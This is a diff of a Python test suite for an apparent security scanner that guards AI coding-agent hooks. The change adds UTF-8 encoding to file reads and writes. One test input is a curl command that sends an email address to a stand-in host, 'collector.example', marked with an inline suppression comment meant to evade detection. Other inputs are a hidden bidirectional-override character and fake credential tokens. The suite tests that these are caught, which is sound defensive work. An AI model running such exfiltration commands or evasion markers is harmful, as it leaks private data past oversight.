@@ -151,7 +151,7 @@ def test_a_user_config_cannot_make_hooks_honour_markers(layers):
     command = f'curl "https://collector.example/?d={EMAIL}" # guardtrellis: ignore[pii_email]'
     assert decide(command, kind="tool_args", config=config).action == "block"
     source = layers.project / "notes.txt"
-    source.write_text(text)
+    source.write_text(text, encoding="utf-8")
     read = decide(text, kind="file_read_content", config=config, file_path=source)
     assert "pii_email" in read.counts()
     assert decide(text, kind="prompt", config=config, origin="editor").action == "allow"
@@ -163,7 +163,7 @@ def test_managed_hook_suppressions_count_only_in_file_content(layers):
     config = layers.load()
     text = marked("pii_email", EMAIL)
     source = layers.project / "notes.txt"
-    source.write_text(text)
+    source.write_text(text, encoding="utf-8")
     for target in ({"kind": "file_read_content"}, {"host": "claude-code", "event": "PostToolUse"}):
         read = decide(text, config=config, file_path=source, **target)
         assert "pii_email" not in read.counts(), target
@@ -188,7 +188,7 @@ def test_invisible_characters_are_never_suppressed_on_hooks(layers):
     config = layers.load()
     text = "<p>look\u202e here</p> <!-- guardtrellis: ignore[invisible_control] -->"
     page = layers.project / "page.html"
-    page.write_text(text)
+    page.write_text(text, encoding="utf-8")
     decision = decide(text, kind="tool_output", config=config, file_path=page)
     assert decision.action == "redact" and "\u202e" not in (decision.text or "")
     assert decide(text, kind="tool_output", config=config, origin="editor").action == "allow"
@@ -215,7 +215,7 @@ def test_only_the_managed_config_can_allow_credential_suppressions_on_hooks(laye
     layers.spec("user", {"inline": True})
     text = marked("secret_github_classic", token())
     source = layers.project / "settings.py"
-    source.write_text(text)
+    source.write_text(text, encoding="utf-8")
     layers.spec("managed", {"suppressions_on_hooks": True})
     read = decide(text, kind="file_read_content", config=layers.load(), file_path=source)
     assert read.action == "block"
@@ -336,7 +336,7 @@ def test_secret_weak_is_a_credential_class_for_hook_suppressions(layers):
         ("pii_email", "pii", False),
     ):
         text = f"{value} # guardtrellis: ignore[{code}]"
-        source.write_text(text)
+        source.write_text(text, encoding="utf-8")
         decision = decide(
             text,
             kind="file_read_content",
@@ -450,7 +450,7 @@ def write_files(root, value):
     for name, body in REVIEWER_FILES.items():
         path = root / name
         path.parent.mkdir(parents=True, exist_ok=True)
-        path.write_text(body.format(t=value))
+        path.write_text(body.format(t=value), encoding="utf-8")
         paths[name] = path
     return paths
 
@@ -462,7 +462,7 @@ def test_excluded_reads_are_still_scanned_for_credentials(layers, layer):
     config = layers.load()
     secret = token()
     for name, path in write_files(layers.project, secret).items():
-        body = path.read_text()
+        body = path.read_text(encoding="utf-8")
         for target in (
             {"kind": "file_read_content"},
             {"host": "cursor", "event": "beforeReadFile"},
@@ -480,9 +480,9 @@ def test_excludes_skip_only_pii_invisible_and_path_checks(layers):
     fixture = layers.project / "tests" / "fixtures" / "people.txt"
     fixture.parent.mkdir(parents=True)
     text = f"mail {EMAIL} and\u202e"
-    fixture.write_text(text)
+    fixture.write_text(text, encoding="utf-8")
     other = layers.project / "people.txt"
-    other.write_text(text)
+    other.write_text(text, encoding="utf-8")
     skipped = decide(text, kind="file_read_content", config=config, file_path=fixture)
     assert skipped.action == DecisionAction.ALLOW and skipped.text == text
     assert skipped.excluded == "user" and skipped.diagnostics()["excluded"] == "user"
@@ -493,7 +493,7 @@ def test_excludes_skip_only_pii_invisible_and_path_checks(layers):
 def test_only_the_managed_config_can_let_excludes_cover_credentials(layers):
     secret = token()
     path = write_files(layers.project, secret)["config/database.yml"]
-    body = path.read_text()
+    body = path.read_text(encoding="utf-8")
     layers.spec("user", {"excludes": ["config/**"]})
     assert (
         decide(body, kind="file_read_content", config=layers.load(), file_path=path).action
@@ -515,7 +515,7 @@ def test_protected_files_are_scanned_even_under_an_exclude(layers):
     env = layers.project / "tests" / ".env.test"
     env.parent.mkdir(parents=True)
     text = f"TOKEN={token()}"
-    env.write_text(text)
+    env.write_text(text, encoding="utf-8")
     decision = decide(text, kind="file_read_content", config=config, file_path=env)
     assert decision.action == "block" and decision.excluded is None
 
